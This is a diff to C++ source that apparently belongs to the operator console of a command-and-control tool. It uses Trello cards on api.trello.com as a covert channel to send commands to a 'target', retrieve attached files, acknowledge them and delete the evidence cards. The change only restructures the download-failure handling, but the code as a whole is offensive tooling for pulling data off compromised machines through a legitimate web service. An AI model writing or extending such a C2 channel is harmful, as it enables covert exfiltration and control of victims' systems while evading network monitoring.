@@ -363,34 +363,34 @@ void RunInteractiveSession(const std::string& targetKey,
                         break;
                     }
                 }
+                if (downloadFailed) break;
+
                 if (!attachUrl.empty()) break;
                 std::this_thread::sleep_for(std::chrono::seconds(1));
             }
             
-            if (downloadFailed) {
-                continue;
-            }
-        
-            if (attachUrl.empty()) {
-                std::cout << "[-] Download timed out.\n";
-                HttpDelete(L"api.trello.com", BuildPath("/1/cards/" + cmdCardId).c_str());
-                continue;
-            }
-        
-            std::cout << "\nDownload URL:\n" << attachUrl << "\n\n";
-            std::cout << "Download the file, then type 'yes' when finished: ";
-            std::string confirm;
-            std::getline(std::cin, confirm);
-        
-            if (confirm == "yes" || confirm == "y") {
-                UpdateCardDesc(cmdCardId, "ACK"); // cmdCardId is the id of the command card
-                std::cout << "[+] Ack sent. Target will delete the command card.\n";
-
-                std::string deletePath = "/1/cards/" + resultCardId;
-                std::wstring wDeletePath = BuildPath(deletePath);
-                HttpDelete(L"api.trello.com", wDeletePath.c_str());
-            } else {
-                std::cout << "[!] Not acknowledged. Command card stays until you ACK manually.\n";
+            if (!downloadFailed) {
+                if (attachUrl.empty()) {
+                    std::cout << "[-] Download timed out.\n";
+                    HttpDelete(L"api.trello.com", BuildPath("/1/cards/" + cmdCardId).c_str());
+                    continue;
+                }
+            
+                std::cout << "\nDownload URL:\n" << attachUrl << "\n\n";
+                std::cout << "Download the file, then type 'yes' when finished: ";
+                std::string confirm;
+                std::getline(std::cin, confirm);
+            
+                if (confirm == "yes" || confirm == "y") {
+                    UpdateCardDesc(cmdCardId, "ACK"); // cmdCardId is the id of the command card
+                    std::cout << "[+] Ack sent. Target will delete the command card.\n";
+    
+                    std::string deletePath = "/1/cards/" + resultCardId;
+                    std::wstring wDeletePath = BuildPath(deletePath);
+                    HttpDelete(L"api.trello.com", wDeletePath.c_str());
+                } else {
+                    std::cout << "[!] Not acknowledged. Command card stays until you ACK manually.\n";
+                }
             }
             continue;
         }
